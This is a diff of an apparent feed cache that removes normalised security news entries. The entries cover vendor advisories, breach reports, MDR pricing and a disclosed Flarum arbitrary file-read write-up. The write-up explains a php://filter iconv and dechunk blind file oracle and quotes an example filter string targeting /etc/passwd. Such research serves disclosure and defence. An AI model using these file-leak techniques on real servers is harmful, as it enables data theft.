@@ -2,254 +2,6 @@
   "counts": {},
   "history": [
     {
-      "norm": "friday squid blogging largest squid ever filmed p this href story largest squid ever filmed december 2006 near japan s ogasawara islands p p usual you can also use this squid post talk about security stories news i haven t covered p p href moderation policy p",
-      "ts": 1795828481.4072154
-    },
-    {
-      "norm": "critical vulnerabilities n able n central prompt hosted shutdown h2 style direction ltr overview h2 p style direction ltr span style font size undefined november 9 2026 n able span href style font size undefined announced span span style font size undefined responding public disclosure critical vulnerabilities affecting span href style font size undefined n central span span style font size undefined remote monitoring management rmm platform span p p style direction ltr span style font size undefined public disclosure titled able2shell independent researcher published details proof concept poc code covering 33 issues according disclosure issues include unauthenticated remote code execution rce privilege escalation root credential disclosure unauthorized account creation one unauthenticated chain combines xml external entity xxe session handling weaknesses execute code span span style color rgb 24 128 56 font size undefined nable span span style font size undefined service account other demonstrated chains involve administrator viewing malicious patch metadata use productadmin credentials rapid7 intelligence currently triaging newly published details span p p style direction ltr span style font size undefined before hotfix release november 10 n able reported scanning activity associated published poc code said had no evidence any customer environment had been successfully exploited vendor advised keeping n central deployments offline while developed validated hotfix hosted n central classic environments offline according same notice notice did not yet include cve identifiers cvss scores span p p style direction ltr span style font size undefined n central used managed service providers msps enterprise teams administer endpoints infrastructure compromise rmm server can put downstream managed environments risk n central previously been targeted through separate vulnerabilities including authentication bypass span href style font size undefined covered rapid7 august 2026 span span style font size undefined given platform s administrative reach availability public exploit code rapid7 recommends treating current disclosure emergency span p p style direction ltr span style font size undefined strong update 1 strong span span style font size undefined november 10 2026 n able span href style font size undefined released n central 2026 4 hotfix 2 span span style font size undefined build span span style color rgb 24 128 56 font size undefined span 2026 4 1 26 span span span style font size undefined addressing seven cves vendor span href style font size undefined plans follow up hotfix span span style font size undefined further security updates november 11 n able confirmed hosted n central servers across all regions had been successfully upgraded span p h2 style direction ltr mitigation guidance h2 p style direction ltr span style font size undefined strong rapid7 strongly recommends organizations operating premises n central servers upgrade n central strong span span style color rgb 24 128 56 font size undefined span strong 2026 4 hotfix 2 strong span span span style font size undefined strong build strong span span style color rgb 24 128 56 font size undefined span strong 2026 4 1 26 strong span span span style font size undefined strong emergency basis outside normal patching cycles keep servers offline until successfully upgraded strong span span style font size undefined hosted servers upgraded n able span p p style direction ltr span style font size undefined customers both hosted premises environments must also upgrade their agents probes maintain communication upgrade agents first then probes following span href style font size undefined vendor s compatibility guidance span span style font size undefined patch management engine pme span p ul li style direction ltr p style direction ltr span style font size undefined strong affected versions strong span span style font size undefined researcher reports testing n central appliance span span style color rgb 24 128 56 font size undefined span 2026 4 0 31 span span span style font size undefined n able s current notice does not specify full affected version range span p li li style direction ltr p style direction ltr span style font size undefined strong fixed versions strong span span style font size undefined n central span span style color rgb 24 128 56 font size undefined span 2026 4 hotfix 2 span span span style font size undefined build span span style color rgb 24 128 56 font size undefined span 2026 4 1 26 span span span style font size undefined addresses seven cves listed below span p li ul p style direction ltr span style font size undefined according span href style font size undefined n able s release notes span span style font size undefined hotfix addresses span p p p table colgroup col style width 23 076923076923077 col style width 76 92307692307693 colgroup thead tr th p style direction ltr span style font size undefined strong cve strong span p th th p style direction ltr span style font size undefined strong description strong span p th tr thead tbody tr td p style direction ltr href style font size undefined cve 2026 125883 span p td td p style direction ltr span style font size undefined multiple xxe vulnerabilities span p td tr tr td p style direction ltr href style font size undefined cve 2026 125878 span p td td p style direction ltr span style font size undefined multiple ognl injection vulnerabilities span p td tr tr td p style direction ltr href style font size undefined cve 2026 125879 span p td td p style direction ltr span style font size undefined local privilege escalation root through span span style color rgb 24 128 56 font size undefined nable span span style font size undefined writable syslog ng configuration span p td tr tr td p style direction ltr href style font size undefined cve 2026 125880 span p td td p style direction ltr span style font size undefined stored xss through mms3 patch metadata administrator context span p td tr tr td p style direction ltr href style font size undefined cve 2026 125881 span p td td p style direction ltr span style font size undefined schema hint ssrf through service import schema validation span p td tr tr td p style direction ltr href style font size undefined cve 2026 125882 span p td td p style direction ltr span style font size undefined rce through file repository upload path traversal credited nate fair sprocket security span p td tr tr td p style direction ltr href style font size undefined cve 2026 91000 span p td td p style direction ltr span style font size undefined local privilege escalation through insecure ipc channels span p td tr tbody table p p p style direction ltr span style font size undefined further security updates planned follow up hotfix organizations should monitor vendor s guidance apply subsequent fixes they become available span p p style direction ltr span style font size undefined rapid7 also recommends reviewing n central servers downstream managed systems signs compromise engaging incident responders if suspicious activity identified span p p style direction ltr span style font size undefined latest mitigation guidance please refer span href style font size undefined n able s security incident notice span span style font size undefined span p h2 span style font size undefined rapid7 customers span h2 h3 style direction ltr span style color rgb 67 67 67 exposure command vulnerability management nexpose span h3 p style direction ltr span style font size undefined exposure command vulnerability management nexpose customers can identify n able n central potential vulnerabilities based presence software remote unauthenticated checks release november 11th 2026 note potential check type must enabled scan template before scanning span p p style direction ltr span style font size undefined unauthenticated checks validate vulnerable versions development span p h3 intelligence hub h3 p style direction ltr span style font size undefined customers leveraging rapid7 s intelligence hub can access suricata detection rules cve 2026 125883 cve 2026 125878 cve 2026 125879 cve 2026 125880 cve 2026 125881 cve 2026 125882 span p h2 style direction ltr updates h2 ul li style direction ltr p style direction ltr span style font size undefined strong november 10 2026 strong span span style font size undefined initial publication span p li li span style font size undefined strong november 11 2026 strong span span style font size undefined added hotfix availability seven cve identifiers hosted upgrade confirmation updated remediation guidance noted planned follow up hotfix span li li span style font size undefined strong november 11 2026 strong span span style font size undefined added availability suricata detection rules within intelligence hub span li li span style font size undefined strong november 11 2026 strong span span style font size undefined added exposure command vulnerability management nexpose subsection under rapid7 customers section span li ul",
-      "ts": 1795828481.7509735
-    },
-    {
-      "norm": "friday squid blogging giant squid newfoundland p two href history p p usual you can also use this squid post talk about security stories news i haven t covered p p href moderation policy p",
-      "ts": 1795828486.478473
-    },
-    {
-      "norm": "pcloud confirms password manager hack after suspicious login alerts pcloud pass password manager suffered cyberattack users reporting unknown devices had connected their accounts even two factor authentication 2fa enabled",
-      "ts": 1795828486.4784894
-    },
-    {
-      "norm": "boston scientific data breach exposes personal medical info medical technology company boston scientific sending data breach notices individuals affected cyberattack firm",
-      "ts": 1795828486.4784923
-    },
-    {
-      "norm": "unpatched cacti zero day public poc gives remote code execution zero day vulnerability cacti network monitoring platform been publicly disclosed along proof concept exploit lets unauthenticated attackers execute commands vulnerable servers",
-      "ts": 1795828486.4784946
-    },
-    {
-      "norm": "suspected vietnam linked hackers target southeast asia south china sea espionage campaign vietnam sponsored hacking group been attributed attacks targeting southeast asian military government legislative organizations aim gather intelligence south china sea defense military agreements previously undocumented incursion set detailed socradar been codenamed weavelotus activity assessed comprised five intrusions thailand",
-      "ts": 1795828486.4784975
-    },
-    {
-      "norm": "php 8 6 things gonna get lot more strict around here like parent disciplining misbehaving child php s annual update clamps down loose default behaviors curb malicious hacker horseplay",
-      "ts": 1795828486.4785
-    },
-    {
-      "norm": "dialing data inside com s high profile heists p our analysis com affiliate vishing attacks cloud data theft extortion campaigns targeting healthcare finance actionable defense guidance p p post href data inside com s high profile heists appeared first href 42 p",
-      "ts": 1795828486.478503
-    },
-    {
-      "norm": "visa mastercard theft included info useful phishing but not draining bank accounts say researchers no financial details but plenty other clues",
-      "ts": 1795828486.478505
-    },
-    {
-      "norm": "china s armory castle lays siege vmware vcenter zero day during last wave major vmware vcenter security updates china nexus threat group likely already had next zero day up sleeve",
-      "ts": 1795828486.4785075
-    },
-    {
-      "norm": "signal slams door prying ai agents protect privacy apple google microsoft called out failing provide developers adequate ai agent controls",
-      "ts": 1795828486.47851
-    },
-    {
-      "norm": "n0n extortion gang leaks data jpmorgan chase visa mastercard customers data belonging customers three biggest companies global finance been leaked online after hackers breached third party service providers working jpmorgan chase visa mastercard read more my article hot security blog",
-      "ts": 1795828486.4785123
-    },
-    {
-      "norm": "security words matter much tools maybe more talking cloud security using ai cyber leaders finding clear disciplined communication now front line defense capability across enterprise",
-      "ts": 1795828486.4785147
-    },
-    {
-      "norm": "china attackers deployed ai agents autonomously found exploited 0 day take over university server agents kept adapting nearly full day without human direction amazon ciso said",
-      "ts": 1795828486.478517
-    },
-    {
-      "norm": "we missed nvidia ceo scandal rocks ai industry this video dark reading editors discuss some news they didn t get chance cover jensen huang s resignation nvidia microsoft s recent cloud outage",
-      "ts": 1795828486.4785192
-    },
-    {
-      "norm": "dutch data watchdog highlights safety issues ai glasses devices found misinterpret medication instructions other scenarios impacting human safety",
-      "ts": 1795828486.4785223
-    },
-    {
-      "norm": "spy court blasts uk secrecy forces government admit apple backdoor demand notice s existence can acknowledged without harming national security but precise demands remain under wraps",
-      "ts": 1795828486.4785283
-    },
-    {
-      "norm": "artex beyond ai enabled penetration testing platforms ai enabled penetration testing red team frameworks can automate chain reconnaissance vulnerability testing follow actions lowering skill threshold attackers accelerating intrusions when tools misused",
-      "ts": 1795828486.4785318
-    },
-    {
-      "norm": "mdr pricing comparing asset based ingestion based costs p style direction ltr span style font size undefined when comparing span href fundamentals managed detection response mdr target self span style font size undefined mdr span span style font size undefined pricing helps understand same annual budget would buy each provider two proposals similar prices may give analysts access different evidence retain different periods leave your team different responsibilities those differences can affect happens when you need investigate compromised account trace attacker s low slow activity across your environment span p p style direction ltr span style font size undefined security leaders weighing asset based against ingestion based pricing useful comparison starts systems you need protect logs required investigate threats giving providers same requirements budget helps expose decisions behind each quote including you would need exclude pay more include span p h2 style direction ltr asset based vs ingestion based mdr pricing h2 p style direction ltr span style font size undefined under asset based pricing charge tied defined population assets you need establish provider counts workstations servers cloud resources other systems alongside which data sources service capabilities price includes predictable asset count can help budgeting but proposal still needs explain any integration limits additional service charges rapid7 asset defined any physical virtual endpoint server running supported operating system within monitored environment span p p style direction ltr span style font size undefined ingestion based pricing some cost depends volume data collected processed comparison needs account included allowance billable volume measured happens when usage increases retention search supporting infrastructure may also contribute overall cost depending commercial model rapid7 mdr customers access 13 months hot storage logs standard span p p style direction ltr span style font size undefined whichever approach you evaluating include technology analysts response support needed deliver service siem ingestion charge own cannot compared directly mdr subscription includes investigation response both proposals need account work your organization expects provider perform this clarity key successful partnership span p h2 style direction ltr make like like mdr pricing comparison h2 p style direction ltr span style font size undefined give each provider same asset inventory required data sources retention needs response expectations then ask fits within your annual budget any exclusions should visible proposal so you can judge their operational consequences before committing span p p style direction ltr span style font size undefined example one proposal might accommodate endpoint identity data while requiring you limit high volume network sources another might accommodate those sources but lack investigation capability your team needs looking mdr price per endpoint per gigabyte not resolve difference you need see service uses available data span p p style direction ltr span style font size undefined use these questions during initial demonstration turn pricing discussion into practical comparison span p p p table colgroup col style width 10 594179167112378 col style width 21 372676480510826 col style width 32 09110582659283 col style width 35 94203852578397 colgroup tbody tr td p style text align center direction ltr span style font size undefined strong comparison area strong span p td td p style text align center direction ltr span style font size undefined strong ask provider strong span p td td p style text align center direction ltr span style font size undefined strong evidence request strong span p td td p style text align center direction ltr span style font size undefined strong rapid7 s approach strong span p td tr tr td p style direction ltr span style font size undefined breadth collection span p td td p style direction ltr span style font size undefined which required sources fit within this budget span p td td p style direction ltr span style font size undefined list included sources exclusions extra charges span p td td p style direction ltr span style font size undefined asset based pricing unlimited ingestion supporting native third party telemetry across endpoint cloud identity email network confirm coverage your required sources proposal span p td tr tr td p style direction ltr span style font size undefined depth collection span p td td p style direction ltr span style font size undefined which events fields collected filtered summarized span p td td p style direction ltr span style font size undefined sample records showing reaches investigation platform span p td td p style direction ltr span style font size undefined rapid7 ingests normalizes telemetry supported technologies use demonstration proof concept verify which events fields your integrations provide span p td tr tr td p style direction ltr span style font size undefined detection value span p td td p style direction ltr span style font size undefined does this data support threats we need detect span p td td p style direction ltr span style font size undefined detection walkthrough showing data dependencies span p td td p style direction ltr span style font size undefined investigations combine security telemetry vulnerability asset risk context completed threat hunts show rationale data examined queries any linked investigations span p td tr tr td p style direction ltr span style font size undefined investigation history span p td td p style direction ltr span style font size undefined long data retained can analysts search span p td td p style direction ltr span style font size undefined search against older records retrieval costs explained span p td td p style direction ltr span style font size undefined rapid7 provides 13 months log retention confirm history available each data type 3rd party endpoint alerts different availability log based searches span p td tr tr td p style direction ltr span style font size undefined response scope span p td td p style direction ltr span style font size undefined your team do after validating threat span p td td p style direction ltr span style font size undefined case walkthrough documented responsibilities span p td td p style direction ltr span style font size undefined rapid7 mdr includes unlimited incident response covering investigation containment threat eradication incident reports document findings attacker timelines recommended corrective actions span p td tr tr td p style direction ltr span style font size undefined cost variability span p td td p style direction ltr span style font size undefined changes bill assets data volumes grow span p td td p style direction ltr span style font size undefined calculation using your growth assumptions span p td td p style direction ltr span style font size undefined asset based pricing unlimited ingestion removes data volume billing unit request written calculation additional billable assets changes service scope span p td tr tbody table h2 span style font size undefined keyloop s experience shows about mdr value span h2 p style direction ltr span style font size undefined alan simpson now rapid7 s field ciso ability collect previously restricted data made practical difference during his time span href target blank span style font size undefined keyloop span span style font size undefined span span style font size undefined em we previously ingesting around 250 gb day into splunk after moving rapid7 we reached 1 4 tb day including netflow full dns logging web application firewall logs these sources we d previously had limit simply weren t collecting so we gained much better visibility coverage em span p p style direction ltr span style font size undefined change also extended history available investigation greater certainty about long evidence would remain accessible span span style font size undefined em we also moved around 90 days retention splunk 13 months rapid7 even those 90 days couldn t relied retention depended much data we ingesting time having longer predictable history made real difference em span p p style direction ltr span style font size undefined price predictability key keyloop grew through seven mergers acquisitions each bringing different data profile his experience illustrates collection retention belong buying decision although these figures alone do not establish like like cost saving span p h2 style direction ltr compare mdr pricing beyond log volume h2 p style direction ltr span style font size undefined once you understand which data fits within quote examine provider can do collecting more logs can close visibility gaps but useful investigations depend relevant events consistent timestamps enough context connect activity user system ai assisted investigation also depends foundation required event never recorded leaves investigation gap span p p style direction ltr span style font size undefined infrastructure design can improve usefulness evidence routing access management interface through controlled path example creates clearer monitoring point helps distinguish expected access activity requiring investigation this log volume detection rule counts need assessed alongside environment operates span p p style direction ltr span style font size undefined during proof concept choose threat scenario relevant your business ask provider demonstrate detection evidence gathering response you should able see which records support conclusion happens if required source unavailable span p h2 style direction ltr your mdr cost change you grow h2 p style direction ltr span style font size undefined repeat comparison using plausible change such acquisition additional cloud workloads enabling previously excluded log source asset based pricing calculate effect additional billable assets changes scope ingestion based pricing examine increased daily volume applicable commitments retention requirements assuming asset counts stay same rapid7 contract renewals capped 5 uplift contract term not per year span p p style direction ltr span style font size undefined ask both providers document assumptions including implementation effort required licenses work your team continue perform you can then assess budget covers today which evidence remains unavailable would cost accommodate changes you expect span p p style direction ltr href services managed detection response mdr target self span style font size undefined explore rapid7 mdr span span style font size undefined discuss pricing based your assets required data sources retention needs response scope span p p style direction ltr span style font size undefined em referenced rapid7 contract terms capabilities correct time publishing subject change em span p",
-      "ts": 1795828486.4785361
-    },
-    {
-      "norm": "policy disclosure 2026 edition since 2021 project zero followed 90 30 vulnerability disclosure policy allowing vendors up 90 days remediate vulnerability plus extra 30 days soak time patch rollout our goal encourage faster patching give vendors time deliver patches users advent ai assisted vulnerability discovery exploitation changed threat landscape such vulnerability remediation timeline encouraged our disclosure policy clearly insufficient llms increased speed which attackers can find exploit vulnerabilities alongside risk multiple parties including malicious ones discover same bug vulnerability reported today presents much higher immediate risk users than one reported last year this environment crucial vendors move towards remediating vulnerabilities faster",
-      "ts": 1795828486.478541
-    },
-    {
-      "norm": "smashing security podcast 492 hackers turned russian cars into pumpkins you re driving your chinese suv when dashboard goes dark ten minutes later your phone rings stranger says they ve got digital key your car would you like back course you would ll 550 meanwhile three men been charged over scheme used deepfakes company bosses steal around 130 million hear more about happened simple human trick can foil fakes all this more episode 492 smashing security podcast cybersecurity expert keynote speaker graham cluley special guest danny palmer",
-      "ts": 1795828486.4785447
-    },
-    {
-      "norm": "xg files falcon c2 flying under browser radar p we uncover falcon c2 browser based threat framework targeting governments via malicious scripts extensions antino implant p p post href xg files falcon c2 flying under browser radar appeared first href 42 p",
-      "ts": 1795828486.4785478
-    },
-    {
-      "norm": "blind trust stealing credentials through csp content security policy supposed safety net stops html injection turning into xss usually works but sometimes doesn t because policy allows lists domain h",
-      "ts": 1795828486.4785514
-    },
-    {
-      "norm": "exchange breakfast turla s cereal tricks not kids eset research describes turla s cereal toolset featuring novel exchange email collection module unique c c mechanism sophisticated net execution tricks",
-      "ts": 1795828486.4785547
-    },
-    {
-      "norm": "pinnacle crowdsourced security live hacking event intigriti can do businesses intigriti typically runs two types hacking events live hacking events targeted engagements where hand picked ethical hackers invited hunt vulnerabilities specific company s systems conference hacking events take place site existing industry gatherings bringing company s program hackers who already vicinity this article first two parts we focus live hacking events understand they involve they mean companies",
-      "ts": 1795828486.4785585
-    },
-    {
-      "norm": "turning up heat inside attacks europe s refrigeration systems p unit 42 examines recent cyberattacks targeting european refrigeration systems outlines defense mitigation strategies p p post href up heat inside attacks europe s refrigeration systems appeared first href 42 p",
-      "ts": 1795828486.4785616
-    },
-    {
-      "norm": "pcloud password manager hit cyber attack involving email address exposure login attempts cross platform password manager pcloud pass confirmed targeted cyber attack after users reported seeing unknown devices being connected their accounts cyber attack targeting pcloud pass occurred which promptly contained pcloud team swiss company said response number posts reddit unfortunately small number pcloud pass user email",
-      "ts": 1795878806.4077458
-    },
-    {
-      "norm": "cto ransomwarehelp indicted wire fraud chief technology officer co founder ransomwarehelp com six year old florida business claimed use advanced cryptographic tools restore data locked ransomware been charged wire fraud after fbi sting operation found company simply paying attackers decryption key charging victims markup work never performed",
-      "ts": 1795878806.4077659
-    },
-    {
-      "norm": "gta vi isn t out yet scams already full swing cybercriminals attempt cash hype around game luring fans malware laced downloads early access doesn t exist",
-      "ts": 1795878806.407771
-    },
-    {
-      "norm": "metasploit wrapup unauth rce modules network perimeter devices much more",
-      "ts": 1795878806.4077747
-    },
-    {
-      "norm": "barracuda networks your best friend barracuda email security gateway pre auth remote root rce cve 2026 116606 cve 2026 111560 p yes s right today we re aquarium p p strong welcome back yet another watchtowr labs blog post you can begin preparing your comments now strong p figure class kg card kg video card kg width regular div class kg video container video controls controls height 2160 poster preload metadata src width 3840 video div figure h3 id barracuda must we barracuda must we h3 p barracuda s email security gateway solution esg href stranger love p",
-      "ts": 1795878806.4077792
-    },
-    {
-      "norm": "bring tent i ve got coffee lessons sa thorsten may had camp out nuremberg attend sa but real story initiative add formal security apprenticeship program germany thousands young hackers ready join our side",
-      "ts": 1795878806.4077833
-    },
-    {
-      "norm": "want rent internet address white house several staffers white house using computers mobile devices equipped residential proxy services render their internet address available others rent security experts warned today one proxy services russian company whose founder s web hosting business ground zero cyberattacks against election systems arizona illinois 2016",
-      "ts": 1795878806.407787
-    },
-    {
-      "norm": "smashing security podcast 491 ai agents spooking banks bank america message customers please love god stop handing your banking passwords your ai assistant if your robot does something daft your money s your problem not theirs meanwhile company promised rescue ransomware victims without paying criminals stands accused paying criminals propublica s renee dudley case years before indictment plus dropzone ai s edward wu asks happens when ai models break out their test environment go hacking whether ai agents can help overstretched security teams keep up all this more episode 491 smashing security podcast cybersecurity expert keynote speaker graham cluley special guest renee dudley",
-      "ts": 1795878806.4077907
-    },
-    {
-      "norm": "making http header injection critical one prompt you can now escalate http header injection crlf powered desync exploit serve random users redirect your collaborator single prompt we ve just introduced scan check",
-      "ts": 1795878806.407794
-    },
-    {
-      "norm": "slippynunchucks hijacks sogou input method s brand promotion mechanism distribute malware eset research analyzes dns hijacking operation abusing insecure http communications windows versions sogou input method",
-      "ts": 1795878806.4077966
-    },
-    {
-      "norm": "ai pentesting wave pay effort vs pay impact last year version same conversation followed me customer calls conference hallways back into internal meetings i get asked usually mix both curiosity anxiety ai pentesting about replace bug bounty i keep giving same answer which resounding no this not because i think ai weak because i think hype harmless i say no because comparison usually misframed most people comparing tool category",
-      "ts": 1795878806.4078007
-    },
-    {
-      "norm": "gorbag orcs border harvesting intelligence ukraine eset researchers uncover gorbag russia aligned group using simple infostealers harvest data ukrainian organizations near front line",
-      "ts": 1795878806.4078043
-    },
-    {
-      "norm": "tech firms dismantle botnet turned 1 3m tv boxes into proxies google said today worked industry partners dismantle botnet made up more than 1 3 million android tv set top boxes ship malicious software which secretly rents user s internet connection out strangers conducts advertising fraud experts involved takedown say action likely sever botnet s access more than 10 million additional compromised systems including other internet things iot products such android based healthcare devices karaoke machines",
-      "ts": 1795878806.4078083
-    },
-    {
-      "norm": "when confusion reigns trusted vendors must guide their smb customers smbs need guided onboarding supervised protection optimize their investments",
-      "ts": 1795878806.4078119
-    },
-    {
-      "norm": "php2shell revisited intigriti s insights tell us about real world risk php2shell made organizations all over world scramble inventory all their php assets advice consistent patch your instances but severity score 9 2 only tells you bad php2shell could not whether crowd sourced security platform we ability view events like php2shell log4shell through much clearer lens we process reports validate findings get analyze real world outcomes scale this insights report w",
-      "ts": 1795878806.4078157
-    },
-    {
-      "norm": "this month security tony anscombe october 2026 edition php2shell disclosure other major cybersecurity news this month brought into relief need well thought out cyber readiness plans",
-      "ts": 1795878806.4078193
-    },
-    {
-      "norm": "hackers leak personnel data 41 000 homeland security staff including ice border agents us department homeland security had details more than 41 000 staff including ice cbp agents published online not ideal organisation security name read more my article hot security blog",
-      "ts": 1795878806.4078228
-    },
-    {
-      "norm": "intigriti bug bytes 241 october 2026 welcome latest edition bug bytes this month s issue we ll featuring full microsoft edge exploit chain using only logic bugs 1 click rce discord via twitch embed 250k chrome full chain bounty just 6 days xss cloudflare s image endpoint via svg sanitizer bypass 90k google rce via flask session pickle deserialization so much more let s dive october 21 emergency patches released two critical vulnerabilities php s core engine php2shell cve 20",
-      "ts": 1795878806.4078288
-    },
-    {
-      "norm": "threat brief critical vulnerabilities php cve 2026 109618 cve 2026 109619 updated november 19 p cve 2026 109618 cve 2026 109619 critical vulnerabilities php scripting language used globally web servers cms systems p p post href brief critical vulnerabilities php cve 2026 109618 cve 2026 109619 updated november 19 appeared first href 42 p",
-      "ts": 1795878806.4078326
-    },
-    {
-      "norm": "crazy payloads url validation bypass cheat sheet strength our url validation bypass cheat sheet lies contributions web security community today s update no exception we excited introduce improved ip",
-      "ts": 1795878806.4078364
-    },
-    {
-      "norm": "concealing payloads url credentials last year johan carlsson discovered you could conceal payloads inside credentials part url this fascinating me especially because payload not actually visible url",
-      "ts": 1795878806.4078395
-    },
-    {
-      "norm": "introducing url validation bypass cheat sheet url validation bypasses root cause numerous vulnerabilities including many instances ssrf cors misconfiguration open redirection these work using ambiguous urls trigger url",
-      "ts": 1795878806.4078429
-    },
-    {
-      "norm": "gotta cache em all bending rules web cache exploitation through years we seen many attacks exploiting web caches hijack sensitive information store malicious payloads however cdns became more popular discrepancies between propriet",
-      "ts": 1795878806.407846
-    },
-    {
-      "norm": "splitting email atom exploiting parsers bypass access controls some websites parse email addresses extract domain infer which organisation owner belongs this pattern makes email address parser discrepancies critical predicting which domain",
-      "ts": 1795878806.407848
-    },
-    {
-      "norm": "listen whispers web timing attacks actually work websites riddled timing oracles eager divulge their innermost secrets s time we started listening them this paper i ll unleash novel attack concepts coax out server secrets",
-      "ts": 1795878806.4078503
-    },
-    {
-      "norm": "fickle pdfs exploiting browser rendering discrepancies imagine ceo random company receives email containing pdf invoice file safari macos preview total price displayed 399 after approval invoice sent accounti",
-      "ts": 1795878806.4078526
-    },
-    {
-      "norm": "hacking hat trick previewing three portswigger research publications coming def con black hat usa we re delighted announce three major research releases portswigger research published both black hat usa def con 32 this post we ll offer quick teaser each talk info",
-      "ts": 1795878806.4078548
-    },
-    {
-      "norm": "onwebkitplaybacktargetavailabilitychanged exotic events xss cheat sheet power our xss cheat sheet we get fantastic contributions web security community this update no exception we had valuable contributions mozilla remove events no",
-      "ts": 1795878806.4078572
-    },
-    {
-      "norm": "refining your http perspective bambdas when you open http request response do you instinctively look suspicious parameter names cors headers some clue request s origin underlying purpose single http messag",
-      "ts": 1795878806.407859
-    },
-    {
-      "norm": "high signal detection exploitation ivanti s pulse connect secure auth bypass rce",
-      "ts": 1795878806.4078617
-    },
-    {
-      "norm": "citrix bleed leaking session tokens cve 2023 4966",
-      "ts": 1795878806.4078639
-    },
-    {
-      "norm": "rce progress ws ftp ad hoc via iis http modules cve 2023 40044",
-      "ts": 1795878806.4078658
-    },
-    {
-      "norm": "leaking file contents blind file oracle flarum h1 id introduction introduction h1 p flarum free open source php based forum software used everything gaming hobbyist sites cryptocurrency discussion quick survey shodan suggests there over 1200 installs exposed internet p p through our research we able leak contents arbitrary local files flarum through blind oracle conduct blind ssrf attacks only basic user account p p em we continue perform original security research effort alert our customers zero day vulnerabilities their attack surface users our href surface management platform our customers first know when they affected vulnerabilities em p h1 id understanding flarum software understanding flarum software h1 p since flarum open source software there no need reverse engineering we quickly realised vast majority code flarum installation comes code flarum framework code repository which available href github first step analysing application figure out which routes accessible unlike many other software applications we assess assetnote due flarum s nature forum software majority installations typically permit users create their own accounts this means authenticated routes also interesting long they don t require administrative permissions p p we quickly figured out files called code routes php code different directories provided routing most application particular code framework core src api routes php code listed lot interesting routes p pre code class language php use flarum api controller use flarum http routecollection use flarum http routehandlerfactory return function routecollection map routehandlerfactory route get forum information map get forum show route tocontroller controller showforumcontroller class send test mail post map post mail test mailtest route tocontroller controller sendtestmailcontroller class code pre p we quickly ruled out lot otherwise interesting routes required admin permissions such code mail test code after while looking through code route route we identified potentially interesting api endpoint allowed users update their forum avatar p pre code class language php upload avatar map post users id avatar users avatar upload route tocontroller controller uploadavatarcontroller class code pre p we then dived into code uploadavatarcontroller code closer look p h1 id looking upload functionality looking upload functionality h1 p code code uploadavatarcontroller code very straightforward p pre code class language php protected function data serverrequestinterface request document document id arr get request getqueryparams id actor requestutil getactor request file arr get request getuploadedfiles avatar return this bus dispatch uploadavatar id file actor code pre p route takes user code id code query parameter file upload named code avatar code dispatches code uploadavatar code action bus this then handled code uploadavatarhandler code class code framework core src user command uploadavatarhandler php code p pre code class language php class uploadavatarhandler use dispatcheventstrait var imagemanager protected imagemanager public function handle uploadavatar command actor command actor user this users findorfail command userid if actor id user id actor assertcan edit user this validator assertvalid avatar command file image this imagemanager make command file getstream this events dispatch avatarsaving user actor image this uploader upload user image user save this dispatcheventsfor user actor return user code pre p here function checks we access change avatar user id which prevents trivial idor however we more interested behavior code imagemanager make code function code imagemanager code sourced intervention image library p h1 id when library code dangerous default when library code dangerous default h1 p intervention image href php image handling manipulation library provides simple interface load store edit images let s start looking documentation code imagemanager code s code make code method p pre code universal factory method create image instance source method highly variable read all input types listed below code pre p library then lists bunch methods you can use supply image p pre code string path image filesystem string url image allow url fopen must enabled string binary image data string data url encoded image data string base64 encoded image data resource php resource type gd when using gd driver object imagick instance when using imagick driver object intervention image image instance object splfileinfo instance handle laravel file uploads via symfony component httpfoundation file uploadedfile code pre p this immediately raises alarm bells we providing string this method not exactly but object code tostring code magic method full control happy path this just works since one options binary image data but happens if we upload file containing url p p understand impact let s dive into sources image library p pre code class language php namespace intervention image abstract class abstractdecoder public function init data this data data switch true case this isgdresource return this initfromgdresource this data case this isimagick return this initfromimagick this data case this isinterventionimage return this initfrominterventionimage this data case this issplfileinfo return this initfrompath this data getrealpath case this isbinary return this initfrombinary this data case this isurl return this initfromurl this data case this isstream return this initfromstream this data case this isdataurl return this initfrombinary this decodedataurl this data case this isfilepath return this initfrompath this data isbase64 after isfilepath prevent false positives case this isbase64 return this initfrombinary base64 decode this data default throw notreadableexception image source not readable code pre p we interested particular functionality when string supplied url so let s see checks done p pre code class language php public function isurl return bool filter var this data filter validate url public function initfromurl url options http method get protocol version 1 1 force use http 1 1 service mesh environment envoy header accept language en r n user agent mozilla 5 0 windows nt 6 1 applewebkit 537 36 khtml like gecko chrome 97 0 4692 71 safari 537 36 r n context stream context create options if data file get contents url false context return this initfrombinary data throw notreadableexception unable init given url url code pre p our user input gets passed into code file get contents code without any validation except must look like url this known incredibly dangerous one limitation content leak must valid image otherwise error thrown when library parses contents we can start brainstorm ways we can abuse this functionality p ul li we could pass internal url such code possibly leak image if exists li li we could pass internal url such code conduct blind ssrf attack li li more worryingly despite stream context php happy accept code file code uri so input like code file home foo secret png code could possibly reveal contents image local filesystem li ul p while these definitely vulnerabilities they context dependent not so impactful can we do better turns out using blind file oracle we can p h1 id blind file oracles 101 blind file oracles 101 h1 p first revealed downunderctf 2022 there technique leaking contents arbitrary files using code php code wrapper even if output file read not given user our case files we want read most likely not going form valid images so this perfect application this technique summary this attack hinges two features code php filter code wrapper p p first filter wrapper supports converting between two different charsets using code convert iconv code function instance request code php filter convert iconv latin1 utf 32 resource etc passwd code would take contents code etc passwd code convert latin1 charset utf 32 this case file content gets mapped something like this p pre code latin1 root x utf 32 r 0 0 0o 0 0 0o 0 0 0t 0 0 0 0 0 0x 0 0 0 0 0 0 code pre p note output blows up 4x size because each latin1 char encoded fixed 4 bytes utf 32 if we repeat this process string blow up 16x 64x 256x size so eventually string grow so large exceed memory limit cause php process stop return 500 however if file we point empty does not exist no 500 error generated this forms oracle we can use test emptiness p p own this not so useful but php another interesting feature code dechunk code filter code dechunk code filter intended parsing http chunks but behavior arbitrary strings follows p ul li if string single line begins one code 0 9a fa f code whole line removed li li otherwise string remains untouched li ul p we can now leak information file follows p ul li base64 encode file using code convert base64 encode code function li li apply dechunk filter li li blow up string multiple times using latin1 utf32 conversion li ul p if we don t get 500 we know file contents base64 must started one code 0 9a fa f code otherwise if we do get 500 we know can t started those characters so must code g zg z code p p full file leak more complicated uses multiple iconv conversions swap other characters front precisely determine which character front gory details explained original challenge s href script href post written synacktiv p p summarising simple modification above script we able use technique leak contents any file server p h1 id remediation remediation h1 p flarum fixed this vulnerability promptly versions code 1 8 0 code no longer vulnerable their advisory available href vulnerability assigned cve 2023 40033 p p we tried reaching out developers code intervention image code several times some suggestions make library less vulnerable default but got no response if you using this library best way ensure you not vulnerable never passing user data directly into constructor if you wanting turn upload into image pass file path uploaded tempfile instead p h1 id conclusion conclusion h1 